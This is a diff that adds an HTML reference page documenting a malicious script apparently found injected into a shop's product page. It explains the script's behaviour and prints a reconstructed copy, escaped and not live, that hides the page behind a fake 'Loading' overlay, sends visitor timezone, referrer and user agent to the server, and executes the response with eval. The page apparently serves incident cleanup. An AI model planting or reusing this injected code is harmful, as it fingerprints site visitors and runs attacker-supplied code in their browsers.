@@ -1,0 +1,189 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Old Redirect Script Reference</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      line-height: 1.5;
+      margin: 32px;
+      color: #202124;
+      background: #fafafa;
+    }
+    main {
+      max-width: 1100px;
+      margin: 0 auto;
+      background: #fff;
+      border: 1px solid #ddd;
+      border-radius: 8px;
+      padding: 24px;
+    }
+    h1 {
+      margin-top: 0;
+      font-size: 28px;
+    }
+    code,
+    pre {
+      font-family: Consolas, Monaco, monospace;
+      font-size: 13px;
+    }
+    pre {
+      overflow: auto;
+      background: #111827;
+      color: #e5e7eb;
+      padding: 16px;
+      border-radius: 6px;
+      white-space: pre-wrap;
+    }
+    .note {
+      background: #fff7d6;
+      border: 1px solid #ead27a;
+      padding: 12px;
+      border-radius: 6px;
+      margin-bottom: 18px;
+    }
+  </style>
+</head>
+<body>
+  <main>
+    <h1>Old Redirect Script Reference</h1>
+    <div class="note">
+      This is a reference reconstruction from the inspected terminal output, not a byte-for-byte backup.
+      It was originally found on <code>product/amethyst-yoga-mat/index.htm</code> and duplicate copies.
+    </div>
+
+    <h2>What It Did</h2>
+    <ul>
+      <li>Loaded <code>jstz.min.js</code> for timezone detection.</li>
+      <li>Changed the page title to <code>Loading</code>.</li>
+      <li>Hid the page body when cookie <code>_eventlo513839ad</code> was absent.</li>
+      <li>Displayed a full-screen <code>Loading... Please wait.</code> overlay with Cancel and Continue buttons.</li>
+      <li>POSTed timezone, referrer, user agent, and a timestamp to <code>location.href</code>.</li>
+      <li>Executed the server response using <code>eval(a)</code>.</li>
+    </ul>
+
+    <h2>Original Pattern</h2>
+    <pre><code>&lt;script id="jstz-js" src="../../ajax/libs/jstimezonedetect/1.0.7/jstz.min.js?ver=1.0.7"&gt;&lt;/script&gt;
+&lt;script id="visitor-decision-flow-js-after"&gt;
+// Execute immediately - don't wait for DOM ready
+(function() {
+    var oldtitle = document.title;
+    document.title = "Loading";
+
+    var co = document.cookie.indexOf("_eventlo513839ad=");
+    if (co !== 0) {
+        if (document.body) {
+            document.body.style.display = 'none';
+        } else {
+            var style = document.createElement('style');
+            style.id = 'vdf-blocking-style';
+            style.textContent = 'body { display: none !important; }';
+            (document.head || document.documentElement).appendChild(style);
+        }
+
+        var overlay = document.createElement('div');
+        overlay.id = 'lo513839ad';
+        overlay.innerHTML = '... Loading... Please wait. Cancel Continue ...';
+        (document.body || document.documentElement).appendChild(overlay);
+    }
+
+    function initWhenReady() {
+        if (typeof jQuery === 'undefined' || typeof jstz === 'undefined') {
+            setTimeout(initWhenReady, 50);
+            return;
+        }
+
+        function showPage() {
+            var blockingStyle = document.getElementById('vdf-blocking-style');
+            if (blockingStyle) {
+                blockingStyle.remove();
+            }
+            jQuery("#lo513839ad").remove();
+            var overlay = document.getElementById('lo513839ad');
+            if (overlay) {
+                overlay.remove();
+            }
+            if (document.body) {
+                document.body.style.display = '';
+                document.body.style.cssText = document.body.style.cssText.replace(/display\s*:\s*none\s*!important\s*;?/gi, '');
+            }
+            jQuery("body").css("display", "").show();
+            document.title = oldtitle;
+        }
+
+        var sent = false;
+        function loadA(t) {
+            if (sent) return;
+            sent = true;
+            jQuery.ajax({
+                url: location.href,
+                type: "POST",
+                cache: false,
+                data: "tz=" + e + "&amp;r=" + document.referrer + "&amp;he=" + encodeURIComponent(navigator.userAgent) + "&amp;imm=" + t + "&amp;_t=" + Date.now(),
+                success: function(a) {
+                    jQuery(document).off("mousemove");
+                    jQuery("body").off("tap");
+                    try {
+                        eval(a);
+                    } catch(err) {
+                        showPage();
+                    }
+                },
+                error: function(xhr, status, error) {
+                    showPage();
+                }
+            });
+        }
+
+        var d = jstz.determine();
+        var e = d.name();
+        var co = document.cookie.indexOf("_eventlo513839ad=");
+
+        if (co == 0) {
+            loadA("p");
+        } else {
+            if (document.body) {
+                jQuery("body").hide();
+            }
+
+            jQuery("#cancelBtn").on("click", function() {
+                showPage();
+            });
+
+            jQuery("#continueBtn").on("click", function() {
+                if (h !== null) {
+                    clearTimeout(h);
+                }
+                loadA("p");
+            });
+
+            jQuery(document).on("mousemove", function() {
+                if (i !== false && h !== null) {
+                    if (j !== false) {
+                        loadA("p");
+                    }
+                    j = false;
+                    clearTimeout(h);
+                }
+            });
+
+            h = setTimeout(function() {
+                i = false;
+                loadA("b");
+            }, 3600000);
+        }
+    }
+
+    if (document.readyState === 'loading') {
+        document.addEventListener('DOMContentLoaded', initWhenReady);
+    } else {
+        initWhenReady();
+    }
+})();
+//# sourceURL=visitor-decision-flow-js-after
+&lt;/script&gt;</code></pre>
+  </main>
+</body>
+</html>
